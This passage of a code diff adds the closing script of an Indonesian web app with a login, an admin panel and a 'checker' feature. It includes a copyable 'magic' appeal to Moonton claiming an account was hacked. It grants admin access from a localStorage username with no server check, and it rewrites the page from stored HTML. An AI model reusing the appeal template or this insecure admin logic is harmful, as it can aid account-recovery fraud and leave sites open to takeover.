+            navigator.clipboard.writeText(result.innerText);
+            showAlert(' Hasil disalin ke clipboard!', 'success');
+        }
+
+        function copyTutorialText() {
+            const t = "I'm here to submit an appeal to my account which was hacked because my account was hacked or stolen by someone I don't know and then changed all the login addresses, please Moonton help me.";
+            navigator.clipboard.writeText(t);
+            showAlert(' Teks sakti disalin!', 'success');
+        }
+
+        function handleWebsiteFile(i) {
+            if (!currentUser?.isAdmin) return;
+            const f = i.files[0];
+            if (!f) return;
+            selectedWebsiteFile = f;
+            const fileName = document.getElementById('websiteFileName');
+            const uploadBtn = document.getElementById('uploadWebsiteBtn');
+            if (fileName) fileName.innerHTML = ` ${f.name}`;
+            if (uploadBtn) uploadBtn.disabled = false;
+        }
+
+        function updateWebsiteWithCode() {
+            if (!currentUser?.isAdmin) return;
+            const code = document.getElementById('websiteCode')?.value.trim() || '';
+            if (!code) return showAlert('Masukkan kode HTML!', 'error');
+            if (confirm('Yakin ingin mengupdate website? Halaman akan reload.')) {
+                localStorage.setItem('websiteCode', code);
+                const d = document.open('text/html', 'replace');
+                d.write(code);
+                d.close();
+            }
+        }
+
+        function uploadWebsiteFile() {
+            if (!currentUser?.isAdmin) return;
+            if (!selectedWebsiteFile) return showAlert('Pilih file!', 'error');
+            const r = new FileReader();
+            r.onload = e => {
+                if (confirm('Yakin ingin mengupdate website? Halaman akan reload.')) {
+                    localStorage.setItem('websiteCode', e.target.result);
+                    const d = document.open('text/html', 'replace');
+                    d.write(e.target.result);
+                    d.close();
+                }
+            };
+            r.readAsText(selectedWebsiteFile);
+        }
+
+        // ==================== INIT ====================
+        const saved = localStorage.getItem('currentUser');
+        if (saved) {
+            try {
+                currentUser = JSON.parse(saved);
+                if (currentUser.username === ADMIN_USERNAME) {
+                    loadUserSettings();
+                    const loginScreen = document.getElementById('loginScreen');
+                    const main = document.getElementById('mainContainer');
+                    const toggle = document.getElementById('sidebarToggle');
+                    
+                    if (loginScreen) loginScreen.style.display = 'none';
+                    if (main) main.style.display = 'block';
+                    if (toggle) toggle.style.display = 'flex';
+                    
+                    updateUserInfo();
+                    generateMenuGrid();
+                    loadAdminDashboard();
+                } else {
+                    // Pastikan user biasa tidak punya akses admin
+                    currentUser.isAdmin = false;
+                    firebaseRequest('GET', `users/${currentUser.username}`).then(u => {
+                        if (u) {
+                            currentUser = u;
+                            localStorage.setItem('currentUser', JSON.stringify(u));
+                            loadUserSettings();
+                            
+                            const loginScreen = document.getElementById('loginScreen');
+                            const main = document.getElementById('mainContainer');
+                            const toggle = document.getElementById('sidebarToggle');
+                            
+                            if (loginScreen) loginScreen.style.display = 'none';
+                            if (main) main.style.display = 'block';
+                            if (toggle) toggle.style.display = 'flex';
+                            
+                            updateUserInfo();
+                            generateMenuGrid();
+                        } else {
+                            localStorage.removeItem('currentUser');
+                        }
+                    }).catch(() => {
+                        localStorage.removeItem('currentUser');
+                    });
+                }
+            } catch(e) {
+                localStorage.removeItem('currentUser');
+            }
+        }
+
+        // Check saved website code
+        const savedCode = localStorage.getItem('websiteCode');
+        if (savedCode && savedCode !== document.documentElement.outerHTML) {
+            if (confirm('Website akan diupdate dengan kode tersimpan. Lanjutkan?')) {
+                const d = document.open('text/html', 'replace');
+                d.write(savedCode);
+                d.close();
+            }
+        }
+
+        document.addEventListener('keypress', e => {
+            if (e.key === 'Enter') {
+                const main = document.getElementById('mainContainer');
+                if (main && main.style.display === 'block' && currentFeature && !checkerActive) {
+                    processCheck();
+                }
+            }
+        });
+
+        document.addEventListener('click', e => {
+            const s = document.getElementById('sidebar');
+            const t = document.querySelector('.sidebar-toggle');
+            if (s && t && !s.contains(e.target) && !t.contains(e.target) && s.classList.contains('open')) {
+                toggleSidebar();
+            }
+        });
+    </script>
+</body>
+</html>
